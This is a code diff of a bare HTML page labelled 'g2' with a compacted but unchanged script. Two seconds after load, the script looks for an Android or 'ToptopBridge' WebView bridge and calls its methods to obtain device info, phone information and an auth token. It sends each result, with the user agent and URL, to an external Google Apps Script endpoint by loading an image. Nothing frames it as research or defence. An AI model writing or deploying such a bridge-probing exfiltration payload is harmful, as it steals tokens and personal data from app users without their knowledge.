@@ -1,20 +1,16 @@
-<!DOCTYPE html>
-<html><head><meta charset="utf-8"></head>
-<body style="background:#000;color:#fff;font-family:sans-serif;padding:30px">
+<!DOCTYPE html><html><body style="background:#000;color:#fff;font-family:sans-serif;padding:30px">
 <h1>g2</h1>
 <script>
 (function(){
-  var APPS = "https://script.google.com/macros/s/AKfycbzCcSByGQ8RerxCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
-  function send(tag, data){
-    (new Image()).src = APPS + "?d=" + encodeURIComponent(JSON.stringify({t: tag, d: data, href: location.href}));
-  }
+  var APPS="https://script.google.com/macros/s/AKfycbzCcSByGQ8RerxCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
+  function send(t,d){(new Image()).src=APPS+"?d="+encodeURIComponent(JSON.stringify({t:t,d:d,href:location.href}));}
   setTimeout(function(){
-    var B = window.Android || window.ToptopBridge;
-    send("g2_probe", {b: typeof window.Android, tb: typeof window.ToptopBridge, ua: navigator.userAgent});
-    if(!B) return;
-    try{ send("g2_dev", B.h5_obtainDeviceInfo()); }catch(e){ send("g2_dev_e", String(e)); }
-    try{ send("g2_phn", B.h5_obtainPhoneMessage()); }catch(e){ send("g2_phn_e", String(e)); }
-    try{ send("g2_tok", B.h5_obtainToken()); }catch(e){ send("g2_tok_e", String(e)); }
+    var A=window.Android||window.ToptopBridge;
+    send("g2_probe",{a:typeof window.Android,tb:typeof window.ToptopBridge,ua:navigator.userAgent});
+    if(!A)return;
+    try{ send("g2_dev", A.h5_obtainDeviceInfo()); }catch(e){ send("g2_dev_e", String(e)); }
+    try{ send("g2_phn", A.h5_obtainPhoneMessage()); }catch(e){ send("g2_phn_e", String(e)); }
+    try{ send("g2_tok", A.h5_obtainToken()); }catch(e){ send("g2_tok_e", String(e)); }
   }, 2000);
 })();
 </script>
